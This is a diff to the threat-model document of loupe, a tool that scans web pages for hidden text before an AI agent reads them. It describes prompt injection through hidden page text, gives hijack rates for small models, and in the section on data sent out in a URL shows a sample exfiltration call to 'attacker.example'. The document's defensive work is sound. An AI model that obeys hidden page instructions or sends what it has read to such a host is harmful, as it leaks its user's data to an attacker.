@@ -4,7 +4,7 @@ loupe stands between an AI agent and the web pages it reads. The attacker it's b
 
 ## Who loupe trusts
 
-The person who runs loupe is trusted, and so is every option they start it with. loupe also trusts this machine and the Python packages it runs on. On the Bright Data backend, it trusts Bright Data to return the page it fetched.
+The person who runs loupe is trusted, and so is every option they start it with. loupe also trusts this machine and the Python packages it runs on. On the Bright Data backend, it trusts Bright Data to return the page it fetched. Under `loupe mcp --upstream`, the server it starts is trusted as far as the person who named it: loupe runs that command with its own environment, credentials included. What that server sends back is trusted no more than a page.
 
 The agent is trusted less. Its tool calls come from a model that a page read earlier may already have steered, so `loupe mcp` checks every argument a call gives and lets none of them change what the server was started with. A page, and everything it links to or a site sends back, is trusted with nothing.
 
@@ -13,6 +13,8 @@ The agent is trusted less. Its tool calls come from a model that a page read ear
 ### Hidden text reaching the model
 
 This is what loupe is for. Both scans look for text a person can't see that a model would still read: text hidden by CSS or by attributes, comments, labels such as `alt` and `aria-label`, meta tags, text in characters that draw nothing, and the rest [how-it-works.md](how-it-works.md#what-the-markup-scan-checks) lists. `loupe mcp`'s `fetch_page` takes what it finds out of the markdown in strip mode, its default, and block mode withholds a page whose hidden text reads like an instruction. Read raw, the six hidden instructions on the canary pages that reach the markdown hijacked Qwen3 4B in 112 of 120 answers. Through `fetch_page` it obeyed none of them ([hijack-rates.md](hijack-rates.md)).
+
+The person who starts `loupe mcp` can choose `--strip instructions`, which takes out only the hidden text worded like an instruction and leaves in what the phrase list doesn't catch, such as a hidden review. A tool call can't choose it, and the server reads no settings file it isn't given, so neither a page nor a project's own files can talk it into taking out less. Under `--upstream`, loupe checks each text the other server returns the same way, from its markup alone, and drops structured content, which would carry the page's text past it.
 
 The rendered checks run in an isolated JavaScript world, so a page's scripts can't patch the browser functions they use and make hidden text look visible.
 
@@ -42,7 +44,11 @@ loupe fetches http and https URLs that have a host. It refuses one with a space 
 
 ### Text aimed at the person reading the output
 
-Page text in the terminal summary has its control and direction-changing characters shown as escapes, so a page can't send an escape sequence to your terminal or reorder what it shows. `loupe report` escapes all page text into HTML and sets a Content-Security-Policy that allows no scripts. loupe never prints the Bright Data token or the Browser API endpoint, nor writes either to a log or a file, and an error that would include the endpoint shows a placeholder.
+Page text in the terminal summary has its control and direction-changing characters shown as escapes, so a page can't send an escape sequence to your terminal or reorder what it shows. `loupe report` escapes all page text into HTML and sets a Content-Security-Policy that allows no scripts. loupe never prints the Bright Data token or the Browser API endpoint, nor writes either to a log or a file, and an error that would include the endpoint shows a placeholder. `loupe log export` puts a `'` before a CSV cell starting with `=`, `+`, `-`, `@`, a tab or a carriage return, since a logged URL is whatever the agent asked for, and a spreadsheet would run such a cell as a formula.
+
+### An audit log that leaks or misses a call
+
+The audit log records what loupe found and did on each call. Of what the page wrote, it keeps only the URL, with any user name and password in it replaced. It's created readable by its owner only. A call whose line can't be written fails, and so does one whose log can't be rotated, so the agent never gets a page the log doesn't show. A server whose log was moved or deleted under it opens a new one at the same path before its next line.
 
 ## What loupe doesn't defend against
 
@@ -60,7 +66,7 @@ loupe's verdict covers its own copy of the page. If the agent fetches the page s
 
 ### Data an agent sends out in a URL
 
-A page that steers an agent can tell it to fetch `https://attacker.example/?notes=` followed by whatever the agent has read, and `loupe mcp` fetches any public URL it's given. The length cap limits what one call carries, but not how many calls an agent makes. Telling such a call from one the person wanted means knowing what the person asked for, which loupe doesn't. That check belongs to the agent's host, which can limit the sites a tool may reach.
+A page that steers an agent can tell it to fetch `https://attacker.example/?notes=` followed by whatever the agent has read, and `loupe mcp` fetches any public URL it's given. The length cap limits what one call carries, but not how many calls an agent makes. Telling such a call from one the person wanted means knowing what the person asked for, which loupe doesn't. That check belongs to the agent's host, which can limit the sites a tool may reach. When the instruction is hidden, loupe takes it out: on the harness's exfiltrate canary, Llama 3.2 3B sent its user's request to the page's server in 67 of 92 raw trials that finished and in none of 100 through loupe. When the page prints it, it sent the request 16 times in 20 through loupe, which leaves visible text alone.
 
 ### Chromium running a hostile page
 
@@ -68,7 +74,7 @@ A rendered scan runs the page's scripts in Chromium. loupe starts local Chromium
 
 ### Calls that keep coming
 
-`loupe mcp` answers one page at a time but doesn't limit how many calls an agent makes, so an agent caught in a loop keeps fetching until something else stops it. Each site still gets its robots.txt obeyed and its crawl delay waited out.
+`loupe mcp` answers one page at a time but doesn't limit how many calls an agent makes, so an agent caught in a loop keeps fetching until something else stops it. Each site still gets its robots.txt obeyed and its crawl delay waited out. Under `--upstream`, loupe sends the other server at most 60 calls a minute and answers a repeated call from its cache, so a looping agent can't spend more of that server's calls than that, though it can still keep itself busy.
 
 ### Everything outside loupe
 
